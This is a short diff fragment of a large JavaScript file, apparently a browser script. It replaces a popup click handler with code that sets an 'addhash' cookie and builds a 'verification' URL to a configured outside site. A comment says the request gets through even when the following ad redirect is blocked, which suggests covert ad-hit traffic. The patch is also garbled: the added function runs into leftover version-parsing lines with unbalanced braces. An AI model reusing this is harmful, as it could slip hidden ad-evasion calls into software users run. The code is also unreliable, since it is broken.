@@ -9956,19 +9956,19 @@
     try {
       const curAdd = getCookieVal('addhash');
       if (!curAdd || curAdd !== addhash) {
-      if (!acc) return;
-      e.preventDefault();
-      e.stopPropagation();
-      if (typeof e.stopImmediatePropagation === 'function') e.stopImmediatePropagation();
-      openProfilePopup();
-    }, true);
-  }
+        document.cookie = 'addhash=' + encodeURIComponent(addhash) + '; path=/; max-age=600';
+      }
+    } catch (e) {}
 
-  // ==========================================
-  // 7. SETTINGS SCREENS CREATION & LOGIC
-  // ==========================================
-  function parseSemver(tag) {
-    const s = String(tag || '').trim().replace(/^v/i, '');
+    const cfg = resolveVerificationConfig();
+    function buildVerifyUrl() {
+      return cfg.msite + '?' + encodeURIComponent(cfg.qury) + '=' + encodeURIComponent(addhash) + '&a=y&t=' + Math.random();
+    }
+
+    let activeIframe = null;
+    function triggerVerificationHit() {
+      const targetUrl = buildVerifyUrl();
+      // Primary HTTP GET reaches subdomain even if subsequent 301 ad target is blocked/throttled
     const m = s.match(/(\d+)\.(\d+)(?:\.(\d+))?/);
     if (!m) return { major: 0, minor: 0, patch: 0, isPre: false, preRank: 0, preNum: 0 };
     const rest = s.slice(m.index + m[0].length).toLowerCase();
